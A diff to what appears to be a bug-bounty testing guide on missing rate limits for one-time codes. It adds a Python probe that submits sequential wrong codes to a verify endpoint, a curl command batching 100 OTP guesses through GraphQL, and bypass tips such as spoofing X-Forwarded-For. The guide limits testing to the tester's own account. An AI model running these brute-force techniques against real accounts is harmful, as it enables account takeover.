@@ -35,6 +35,55 @@ actually matters, or the throttle keys on something the attacker controls.
 | Response diff on the correct value | length/status difference confirms a hit without logging in |
 | Code accepted after a new code was issued, or `0000`/empty code accepted | invalidation or validation missing |
 
+## Measure it without load
+
+A small, slow sample is the whole test. Against your own account, with the
+correct code known to you:
+
+```python
+#!/usr/bin/env python3
+# rate_probe.py URL FIELD WRONG_START COUNT CORRECT  (your own account only)
+import sys, time, requests
+url, field, start, count, correct = sys.argv[1], sys.argv[2], int(sys.argv[3]), int(sys.argv[4]), sys.argv[5]
+s = requests.Session()  # log in first and set cookies/headers here
+codes = []
+for i in range(count):
+    r = s.post(url, json={field: f"{start + i:06d}"}, timeout=10)
+    codes.append(r.status_code)
+    if r.status_code == 429 or "too many" in r.text.lower():
+        print(f"throttled after {i + 1} attempts"); break
+    time.sleep(0.5)
+print("statuses:", sorted(set(codes)), "attempts:", len(codes))
+r = s.post(url, json={field: correct}, timeout=10)
+print("correct code after the wrong ones:", r.status_code, len(r.text))
+```
+
+If 30–50 wrong attempts pass and the correct one still works, compute the
+attack: `guess_space / observed_rate` (a 6-digit code at 10 requests/second
+falls in about 28 hours on average across parallel sessions, less with
+batching). State that number in the report instead of sending it.
+
+GraphQL batching, one request carrying many guesses:
+
+```bash
+python3 - <<'E' > batch.json
+import json; print(json.dumps([{"query": "mutation($c:String!){verifyOtp(code:$c){ok}}", "variables": {"c": f"{i:06d}"}} for i in range(100)]))
+E
+curl -sk https://H/graphql -H 'Content-Type: application/json' -H "Cookie: $C" --data @batch.json | head -c 400
+# aliases, when arrays are refused:  {a1: verifyOtp(code:"000001"){ok} a2: verifyOtp(code:"000002"){ok} ...}
+```
+
+## Real-world patterns
+
+- 2FA and email-verification codes with no attempt limit on the verify step
+  (the send step was throttled): account takeover when combined with a known
+  password or a pre-auth session.
+- Reset-token check throttled by IP only, bypassed with `X-Forwarded-For`.
+- GraphQL login or OTP mutation reachable through batching while the REST
+  endpoint was limited.
+- `search_disclosed_reports(query="rate limit otp")`, `query="2fa bypass brute"`,
+  `query="graphql batching brute force"`.
+
 ## Proof standard
 
 - Run against **your own** account or resource with a known correct value:
